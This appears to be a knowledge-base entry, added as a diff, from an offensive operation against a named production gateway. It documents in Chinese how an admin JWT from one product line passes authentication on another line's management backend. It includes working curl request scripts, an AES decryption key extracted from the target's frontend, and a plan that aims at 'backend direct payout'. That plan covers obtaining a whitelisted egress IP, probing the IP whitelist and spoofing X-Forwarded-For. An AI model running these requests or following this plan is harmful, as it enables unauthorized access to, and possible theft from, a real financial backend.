@@ -1,0 +1,79 @@
+# 跨产品线 JWT 信任越界：ind 线 ind-auth 管理员 JWT 通过 rns 线 rns-manage 后台用户认证层
+
+## 适用面 / 前置
+- 目标形态：同一集团下多条产品线共用一个 Spring Cloud Gateway + 多个 `<产品线>-manage` 后台微服务；各线网关（ind-*-gw / wsgw）共用同一套网关路由，而后台服务各自做用户认证。
+- 本类缺陷的判据形态：**同一请求在「无 token / 随机串 / 伪签 JWT」时落在 A 分支，换成另一产品线签发的真实 JWT 时翻转到 B 分支（下一层业务校验）**。
+- 前置 1：一把 **ind 线 ind-auth 签发的管理员 HS256 JWT**。可由 ind 管理前端 bundle 里硬编码的开发管理员账号+口令+TOTP 种子零成本换取（见 kb#1031）。**入库不落原值**：原 token 303 字符、`iss=DF`、`aud=["Web"]`、`exp` 到 2029，属真实会话凭据，一律 `<IND_ADMIN_JWT:303字符HS256>` 替代，用时现取。
+- 前置 2：rns 线响应体 AES 契约：**AES-128-CBC-Pkcs7，key = IV**，16 字节密钥从 rns-client 前端 bundle 提取（属公开可复现的协议常量，非账号凭据；本次值见下，若目标轮换需重新提取）。
+- 前置 3：`curl --noproxy '*'` 直连（走平台代理 = 000 / TLS EOF / body 被改写，全是假阴性）；出口 IP 必须固定，因为 400 分支会**回显服务端所见出口 IP**。
+
+## 三步打点（全部只读 GET，零写操作）
+
+请求头族：`M: S2MF`、`Ct: 2`、`x-sys: 1`、`Content-Length: 0`；路径 `/rns-manage/login`；宿主 wsgw 网关域名。
+
+```bash
+H=wsgw.gwpg.cc
+req() { curl -sS --noproxy '*' -D- -o - \
+          -H 'M: S2MF' -H 'Ct: 2' -H 'x-sys: 1' -H 'Content-Length: 0' "$@"; }
+
+# ① 基线：完全不带 Authorization
+req "https://$H/rns-manage/login"
+#   → HTTP/2 200, content-length: 108, x-trace-id: <16hex>-v1.0.0
+#   → 解密: {"code":5004,"msg":"您的登录状态已失效","success":false}   密文 md5 6500b770bc7edc3d140a0c411bcc620
+
+# ② 带另一产品线（ind）签发的管理员 JWT
+req -H "Authorization: <IND_ADMIN_JWT>" "https://$H/rns-manage/login"
+#   → HTTP/2 200, 108B
+#   → 解密: {"code":400,"msg":"登录IP不在白名单【<服务端所见出口IP>】","success":false}   密文 md5 20224d83f98581f26777530be3e8a0f8
+
+# ③ 阴性对照 a：随机非 JWT 串
+req -H "Authorization: zz-not-a-jwt-85bac7b260c401e7c3930ffe" "https://$H/rns-manage/login"
+#   → 解密 code 5004（md5 6500b770…）
+# ③ 阴性对照 b：同 header/payload、签名用我方随机 key 以 HS256 重算的伪造 JWT
+req -H "Authorization: <forged_jwt_same_claims_bad_signature>" "https://$H/rns-manage/login"
+#   → 解密 code 5004（md5 6500b770…）
+```
+
+### 判读
+1. ② 从「登录态失效」翻转到「下一层业务校验（登录 IP 白名单）」⇒ **token 校验层被推开**，跨产品线信任成立。
+2. ③ a/b 均回落 5004 ⇒ 下游**真实校验了 JWT 签名**，不是「只解析 claim / 放行任意三段」；接受 ind token 的唯一解释是**签名密钥被跨产品线共享信任**（ind PROD 的 `crypt_key_auth` 与主站 rns-auth PROD 密钥字面相同）。
+3. 400 分支回显的出口 IP 与本机实测出口一致 ⇒ 该分支确实在 token 校验**之后**、按源 IP 判白名单。
+
+## 离线解密（响应体为 AES 密文）
+```python
+from Crypto.Cipher import AES
+from Crypto.Util.Padding import unpad
+import base64, json
+
+KEY = IV = b'64xiq4pD8WQPKlG0'   # 16B，AES-128-CBC-Pkcs7；取自 rns-client 前端 bundle（协议常量）
+
+def dec(body: bytes) -> dict:
+    raw = body
+    try:                                    # 若响应体是 base64 文本则先解码
+        raw = base64.b64decode(body, validate=True)
+    except Exception:
+        pass
+    return json.loads(unpad(AES.new(KEY, AES.MODE_CBC, IV).decrypt(raw), 16))
+```
+本次验证用 pycryptodome 直接对原始 body 解密；同契约脚本在 rns-client 线上已复用。
+
+## 关键坑（踩过）
+1. **5004 基线有两种形态**：完全无 Authorization 时密文 md5 = `0476b3b78f4e5e23bfdb87a8d27cd854`，解密体多一个 `"body":null`（59B）；带**任意** Authorization（含随机串/伪签）时 md5 = `6500b770bc7edc3d140a0c411bcc620`（47B）。比对基线必须区分这两态，否则会把「token 没生效」误判成「token 生效」。
+2. 走平台代理 → 000 / TLS EOF / body 被改写 = 假阴性，本线一律 `--noproxy '*'`。
+3. 该 400「登录IP不在白名单」是**网络位置控制**，不是身份认证：拿到在册网段的出口（运维/办公出口、同族 CDN 回源、内网跳板）即可换到主站后台登录态。
+4. 不是全站放行：`gw.<domain> POST /rns-client/member/memberInfo` 带 ind JWT / `Bearer ind JWT` / 随机串三者逐字节同形（均 5004）⇒ rns-client 业务面不消费 Authorization 内容。
+5. `GET /rns-manage/` 在本次时刻无 handler（404/0B），不能当判据。
+
+## 证伪条件
+- 若把该 JWT 换成任意同结构伪造签名 JWT 也能得到 400 分支 ⇒「下游验签」结论失效（本轮仍 5004，不成立）。
+- 若无 token 基线也是 400 白名单文案 ⇒ 该分支在 token 校验之前返回，跨线信任结论失效（本轮无 token 与随机串均 5004，不成立）。
+- 若 `/rns-manage/login` 不再回 400 白名单文案 ⇒ 需重测（可能已补鉴权或换路径）。
+
+## 后续最短切口（交规划者）
+1. **白名单是「登录时按源 IP 校验」**：只要拿到一个在册 IP 的出口位置，ind 管理员 JWT 即可换主站管理会话，直达「后台直接出款」。
+2. 该 400 分支会回显服务端所见出口 IP ⇒ 可当作「某出口 IP 是否在册」的**廉价探测器**（每换一个出口打一发 ②，看是 400 还是 5004）。
+3. 若某边缘实例原样回写 `X-Forwarded-For`，可评估伪造白名单 IP 视角；注意本域 XFF 已被 CDN 清洗，勿在本域重试。
+
+## 影响口径（诚实）
+- observed：跨产品线认证信任成立——ind 线管理员身份可直接通过 rns 线后台（rns-manage）的用户认证层；且该 JWT 可由 ind 管理前端 bundle 明文硬编码凭据零成本换取 ⇒ 「任何能读到该前端的人 → 主站后台的已认证身份」。
+- 未自证（故不上调 critical）：未取得任何 rns-manage 业务响应、未进入后台功能面、未做任何资金动作；卡在目标侧登录 IP 白名单（本机出口不在册）。
